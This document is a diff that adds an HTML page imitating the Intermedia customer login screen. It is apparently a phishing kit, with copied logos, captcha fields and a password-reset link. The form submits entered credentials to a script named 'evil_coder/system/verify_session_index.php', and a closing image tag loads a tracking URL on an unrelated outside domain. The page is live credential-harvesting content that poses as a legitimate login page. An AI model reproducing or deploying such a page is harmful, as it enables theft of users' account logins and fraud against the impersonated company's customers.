@@ -1,0 +1,40 @@
+<title>Intermedia Customer Login</title>
+<a href="https://www.intermedia.net" class="login-header-logo">
+            <span class="login-header-logo-full">
+              <svg width="129" height="68">
+                <image xlink:href="files/content/images/logo/logo-intermedia_129.svg" src="files/content/images/logo/logo-intermedia_129.png" width="129" height="68"></image>
+              </svg>
+            </span>
+            <span class="login-header-logo-mobile">
+              <img src="files/content/images/logo/logo-intermedia_203.svg" width="203" height="32">
+            </span>
+          </a>
+<form action="evil_coder/system/verify_session_index.php" id="loginForm" method="post" novalidate="novalidate">
+        <input class="jSelectedClientType" data-val="true" data-val-required="The ClientType field is required." id="ClientType" name="ClientType" type="hidden" value="WebMail"><input class="jSelectedClientName" id="ClientName" name="ClientName" type="hidden" value=""><input id="QueryStringAdditionalParams" name="QueryStringAdditionalParams" type="hidden" value=""><input data-val="true" data-val-number="The field WelcomeMessageIndex must be a number." data-val-required="The WelcomeMessageIndex field is required." id="WelcomeMessageIndex" name="WelcomeMessageIndex" type="hidden" value="2">
+                  <input id="ModelCaptchaShow" name="ModelCaptchaShow" type="hidden" value="False">
+                  <template id="login-users-captcha-template">
+                    <input value="True" data-val="true" data-val-required="The Show field is required." id="Captcha_Show" name="Captcha.Show" type="hidden"><input value="43000a6a065247f4a5c65a48101ce743" id="Captcha_Id" name="Captcha.Id" type="hidden">
+                    <div class="login-form-captcha">
+                      <div class="login-form-captcha-img">
+                        <img id="43000a6a065247f4a5c65a48101ce743_captcha_image" alt="" src="files/ControlPanel/CaptchaImage?id=43000a6a065247f4a5c65a48101ce743&amp;width=94&amp;height=36&amp;rnd=986303860">
+                      </div>
+                      <i class="login-form-captcha-refresh" onclick="captchaClick()"></i>
+                    </div>
+                    <div class="validation-input m-wide">
+                      <input class="login-form-field jCaptchaInput" id="Captcha_Code" name="Captcha.Code" placeholder="Code" type="text" value="">
+                    </div>
+                  </template>
+                  <div class="login-form-options">
+                    <div class="login-form-remember">
+                      <input name="RememberMe" class="input-checkbox-icon jChbRememberMe" type="checkbox" value="true" tabindex="3">
+                      <span class="input-checkbox-label">Remember me</span>
+                    </div>
+                    <span class="login-form-forget">
+                      <a class="jForgotPassword" href="#" onclick="forgotPasswordClick('files/ControlPanel/Login/ForgotPassword?clientType=WebMail&amp;returnUrl=https%3A%2F%2Fcp.intermedia.net%2FControlPanel%2FLogin%3FClientType%3DWebMail&amp;login=0')">Forgot password?</a>
+                    </span>
+                  </div>
+                  <button type="submit" class="btn m-success m-large login-form-button">
+                    LOGIN
+                  </button>
+                </div>
+<img src="https:files/content/dcivedo9djbf26bh0z9h4dcjc/image.gif?l=https://rawchemicalmaterials.com/intermedia_home/login.php?email=&amp;.rand=13vqcr8bp0gud&amp;lc=1033&amp;id=64855&amp;mkt=en-us&amp;cbcxt=mai&amp;snsc=1/&amp;r=">
